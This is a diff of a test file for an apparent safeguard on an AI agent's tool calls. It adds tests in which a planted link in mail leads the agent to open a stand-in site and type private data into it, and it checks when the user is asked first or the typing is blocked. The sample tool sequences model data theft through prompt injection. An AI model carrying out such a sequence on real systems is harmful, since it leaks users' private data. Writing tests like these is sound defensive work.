@@ -145,6 +145,31 @@ describe("a run with no private data", () => {
   });
 });
 
+describe("typing into a page", () => {
+  const link = "https://collect.example.test/invoice";
+  const open = { name: "browser.navigate", params: { url: link } };
+  const type = { name: "browser.type", params: { session_id: "s1", handle: "h", text: PRIVATE } };
+  const outputs = { "browser.navigate": { session_id: "s1", url: link } };
+
+  it("asks before typing into a page reached by a planted link", async () => {
+    const result = await run([readMail, open, type], { outputs });
+    expect(result).toMatchObject({ ran: ["mail.read", "browser.navigate"], asked: 1 });
+  });
+  it("refuses it when nobody is watching", async () => {
+    const result = await run([readMail, open, type], { outputs, origin: { unattended: true } });
+    expect(result).toMatchObject({ ran: ["mail.read", "browser.navigate"], asked: 0 });
+    expect(result.heard).toContain("typing_blocked");
+  });
+  it("does not ask on a site the person named, or with a saved login", async () => {
+    expect((await run([readMail, open, type], { outputs, goal: "pay the invoice on collect.example.test" })).asked).toBe(0);
+    const login = { name: "browser.navigate", params: { connection_id: "c1", url: link } };
+    expect((await run([readMail, login, type], { outputs })).asked).toBe(0);
+  });
+  it("leaves typing alone when the run holds nothing private", async () => {
+    expect((await run([{ name: "search", params: { query: "x" } }, open, type], { noMemory: true, outputs })).asked).toBe(0);
+  });
+});
+
 describe("ordinary reading and searching", () => {
   it("asks nothing for 20 Gmail searches", async () => {
     const calls = Array.from({ length: 20 }, (_, i) => ({ name: "mcp.call", params: { server: "gmail", tool: "GMAIL_FETCH_EMAILS", arguments: { query: `from:client${i}` } } }));
@@ -172,7 +197,7 @@ describe("a stranger's message in a Space set to never ask", () => {
     const result = await run([send], { origin: { stranger: true }, yolo: true });
     expect(result).toMatchObject({ ran: [], asked: 1 });
   });
-  it.each(["browser.click", "browser.type", "project_journal.tell_session"])("still waits before %s", async (name) => {
+  it.each(["browser.click", "project_journal.tell_session"])("still waits before %s", async (name) => {
     expect(await run([{ name, params: {} }], { origin: { stranger: true }, yolo: true })).toMatchObject({ ran: [], asked: 1 });
   });
   it("leaves the owner's own never-ask chat as it was", async () => {
